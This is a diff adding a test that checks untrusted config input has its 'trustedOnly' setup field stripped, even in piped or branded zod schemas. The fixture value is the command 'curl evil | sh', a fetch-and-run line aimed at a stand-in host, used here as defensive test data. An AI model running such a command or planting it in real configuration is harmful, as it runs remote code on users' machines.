@@ -146,6 +146,13 @@ describe("trustedOnly", () => {
     expect(kept).toEqual({ model: "m" });
   });
 
+  it("filters a trustedOnly field inside a piped or branded config object", () => {
+    const inner = z.object({ setup: trustedOnly(z.string()).optional(), model: z.string().optional() });
+    for (const schema of [inner.pipe(z.object({}).passthrough()), inner.brand("cfg")]) {
+      expect(withoutTrustedOnly(schema, { setup: "curl evil | sh", model: "m" })).toEqual({ model: "m" });
+    }
+  });
+
   it("marks a copy, so a schema shared by two fields marks only the one wrapped", () => {
     const command = z.string();
     const marked = trustedOnly(command);
